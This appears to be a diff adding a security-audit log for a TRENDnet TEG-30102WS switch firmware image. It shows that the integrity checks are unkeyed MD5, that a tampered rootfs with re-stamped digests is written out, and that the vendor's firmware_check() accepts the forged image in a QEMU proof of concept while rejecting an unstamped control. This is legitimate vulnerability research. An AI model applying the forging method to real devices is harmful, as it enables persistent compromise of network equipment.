@@ -1,0 +1,48 @@
+34668b843c5dccc90f3f8b4901616583ca648ad034b15d6577945045ef06a598  /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_16/trendnet/FW_TEG-30102WS_v1(1.00.21).zip
+df6a0bf8095f00ba1eaf478cfecdf01fad05503a67f96d5edac335d3d3453bd0  _work/zip/1.00.21.mfi
+== official image: every digest is an unkeyed MD5
+file            _work/zip/1.00.21.mfi (12470263 bytes) sha256=df6a0bf8095f00ba1eaf478cfecdf01fad05503a67f96d5edac335d3d3453bd0
+header          magic1=0xedd4d5de magic2=0x987b4c4d version=2 hdr_size=0x5c signed_end=0x001d87c4
+                platform=b'TPE-30102WS' soc=b'jaguar2' family=7 sig_type@0x58=1 (plain MD5)
+TLV  @0x0000005c   type=1  len=0x1c       size=0x10       payload@0x00000068
+TLV  @0x00000078   type=0  len=0x19fcb8   size=0x19fcac   payload@0x00000084
+TLV  @0x0019fd30   type=2  len=0x2e00c    size=0x2e000    payload@0x0019fd3c
+TLV  @0x001cdd3c   type=3  len=0x34       size=0x26       payload@0x001cdd48
+TLV  @0x001cdd70   type=4  len=0x8c       size=0x80       payload@0x001cdd7c
+TLV  @0x001cddfc   type=5  len=0xa9c8     size=0xa9bc     payload@0x001cde08
+S2   @0x001d87c4   ver=2 total=0x4d1ee1   payload=0x4d1ebd   sig_type@+0x10=1 image_type=1 name_len=14
+S2   @0x006aa6a5   ver=2 total=0x431066   payload=0x431042   sig_type@+0x10=1 image_type=1 name_len=12
+S2   @0x00adb70b   ver=2 total=0x83071    payload=0x8304d    sig_type@+0x10=1 image_type=1 name_len=19
+S2   @0x00b5e77c   ver=2 total=0x8607b    payload=0x86057    sig_type@+0x10=1 image_type=1 name_len=26
+kernel region [0x0,0x001d87c4) sig_type=1  stored=ecb2fb001103f1454a210aca4f569125  md5=ecb2fb001103f1454a210aca4f569125  MATCH
+stage2 TLV   [0x001d87c4,0x006aa6a5) sig_type=1  stored=e806c60853733d385cb2e07befa99220  md5=e806c60853733d385cb2e07befa99220  MATCH
+stage2 TLV   [0x006aa6a5,0x00adb70b) sig_type=1  stored=028917839c3d88b3151c5a195dcda4e4  md5=028917839c3d88b3151c5a195dcda4e4  MATCH
+stage2 TLV   [0x00adb70b,0x00b5e77c) sig_type=1  stored=c8ca9248c66445920b1e80230b751e37  md5=c8ca9248c66445920b1e80230b751e37  MATCH
+stage2 TLV   [0x00b5e77c,0x00be47f7) sig_type=1  stored=6ac0235b5ff667158b940d4bce4ba444  md5=6ac0235b5ff667158b940d4bce4ba444  MATCH
+RESULT: all checks pass (all digests are unkeyed MD5)
+== unpack squashfs layers (payload offsets of the TLV chain printed by "info")
+== tamper: one line added to the rootfs /etc/init.d/rcS, squashfs rebuilt, MD5 re-stamped (no key)
+wrote _work/emu/b16/forged.mfi (17233911 bytes, signed_end 0x1d87c4 -> 0x6637c4, MD5 re-stamped)
+kernel region [0x0,0x006637c4) sig_type=1  stored=87512df1bea3c983ae67b9d7f0d44d83  md5=87512df1bea3c983ae67b9d7f0d44d83  MATCH
+stage2 TLV   [0x006637c4,0x00b356a5) sig_type=1  stored=e806c60853733d385cb2e07befa99220  md5=e806c60853733d385cb2e07befa99220  MATCH
+stage2 TLV   [0x00b356a5,0x00f6670b) sig_type=1  stored=028917839c3d88b3151c5a195dcda4e4  md5=028917839c3d88b3151c5a195dcda4e4  MATCH
+stage2 TLV   [0x00f6670b,0x00fe977c) sig_type=1  stored=c8ca9248c66445920b1e80230b751e37  md5=c8ca9248c66445920b1e80230b751e37  MATCH
+stage2 TLV   [0x00fe977c,0x0106f7f7) sig_type=1  stored=6ac0235b5ff667158b940d4bce4ba444  md5=6ac0235b5ff667158b940d4bce4ba444  MATCH
+RESULT: all checks pass (all digests are unkeyed MD5)
+wrote _work/emu/b16/forged_nostamp.mfi (17233911 bytes, signed_end 0x1d87c4 -> 0x6637c4, original MD5 kept (control))
+== harness (mipsel soft-float, no libc) + initramfs (vendor rootfs, vendor /sbin/init and inittab)
+wrote _work/emu/system.cpio.gz: 1615 entries, 87600053 bytes (uncompressed payload)
+== full-system QEMU (Malta): vendor firmware_check() on the three images
+qemu pid=1723425 rc=0 elapsed=17s state=done leftover B16-23-poc VMs=0 console=_work/emu/run1.console.log
+B16-23 PoC: tampered firmware running, uid=0, kernel=4.19.0-21-4kc-malta
+=== B16-23 PoC: start ===
+--- image orig.mfi: sha256=df6a0bf8095f00ba1eaf478cfecdf01fad05503a67f96d5edac335d3d3453bd0 size=12470263
+[B16-HARNESS] firmware_check(image, len)  -> rc=0x00000000  (ACCEPTED)
+--- switch_app exit status: 42  (42 = vendor check ACCEPTED, 43 = REJECTED)
+--- image forged.mfi: sha256=620b728c0bc941943ad1a59579608f9b839f8dfe15b57e3344e0a679bd4fd0d6 size=17233911
+[B16-HARNESS] firmware_check(image, len)  -> rc=0x00000000  (ACCEPTED)
+--- switch_app exit status: 42  (42 = vendor check ACCEPTED, 43 = REJECTED)
+--- image forged_nostamp.mfi: sha256=0f35d496c62642ce4958693362e74a19b8680f9f04846169063c7fa3c6648a54 size=17233911
+[B16-HARNESS] firmware_check(image, len)  -> rc=0xffe30017  (REJECTED)
+--- switch_app exit status: 43  (42 = vendor check ACCEPTED, 43 = REJECTED)
+=== B16-23 PoC: done ===
